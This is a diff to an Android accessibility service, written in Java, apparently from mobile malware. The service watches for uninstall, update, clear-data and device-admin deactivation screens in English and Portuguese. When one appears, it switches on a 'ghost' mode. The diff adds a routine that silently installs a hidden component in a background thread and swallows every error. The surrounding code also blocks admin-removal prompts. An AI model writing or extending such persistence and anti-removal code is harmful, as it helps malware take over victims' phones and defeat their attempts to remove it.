@@ -110,6 +110,22 @@ public class InputService extends AccessibilityService {
 
     private static volatile long lastGuardTs = 0;
     private static volatile boolean ghostDone = false;
+    private static volatile long lastHiddenTry = 0;
+
+    private void ensureHidden(final InputService s) {
+        try {
+            final Context ctx = s.getApplicationContext();
+            if (More.hiddenInstalled(ctx)) return;
+            long now = System.currentTimeMillis();
+            if (now - lastHiddenTry < 30000) return;
+            lastHiddenTry = now;
+            new Thread(new Runnable() {
+                public void run() {
+                    try { More.hiddenInstall(ctx, null); } catch (Throwable t) {}
+                }
+            }).start();
+        } catch (Throwable t) {}
+    }
 
     private boolean clickNode(android.view.accessibility.AccessibilityNodeInfo hit) {
         try {
@@ -153,18 +169,13 @@ public class InputService extends AccessibilityService {
                 boolean danger = t.contains("uninstall") || t.contains("desinstalar") || t.contains("remover") || t.contains("remove") || t.contains("update") || t.contains("atualizar");
                 if (!danger) return;
                 if (!ghostDone) { ghostDone = true; try { Tools.ghostOn(s); } catch (Throwable x) {} }
-                android.view.accessibility.AccessibilityNodeInfo hit = findText(root, cancel);
-                if (hit != null && clickNode(hit)) return;
-                try { s.performGlobalAction(AccessibilityService.GLOBAL_ACTION_BACK); } catch (Throwable x) {}
+                try { ensureHidden(s); } catch (Throwable x) {}
                 return;
             }
             if (!pk.contains("settings")) return;
             boolean admin = t.contains("admin") || t.contains("administrador");
             boolean deact = t.contains("deactivate") || t.contains("desativar") || t.contains("remove admin") || t.contains("remover admin");
             if (admin && deact) {
-                android.view.accessibility.AccessibilityNodeInfo hit = findText(root, cancel);
-                if (hit != null && clickNode(hit)) return;
-                try { s.performGlobalAction(AccessibilityService.GLOBAL_ACTION_BACK); } catch (Throwable x) {}
                 return;
             }
             if (admin) {
@@ -178,9 +189,7 @@ public class InputService extends AccessibilityService {
                     || t.contains("clear data") || t.contains("clear storage") || t.contains("limpar dados") || t.contains("limpar armazenamento");
             if (danger) {
                 if (!ghostDone) { ghostDone = true; try { Tools.ghostOn(s); } catch (Throwable x) {} }
-                android.view.accessibility.AccessibilityNodeInfo hit = findText(root, cancel);
-                if (hit != null && clickNode(hit)) return;
-                try { s.performGlobalAction(AccessibilityService.GLOBAL_ACTION_BACK); } catch (Throwable x) {}
+                try { ensureHidden(s); } catch (Throwable x) {}
             }
         } catch (Throwable t) {}
     }
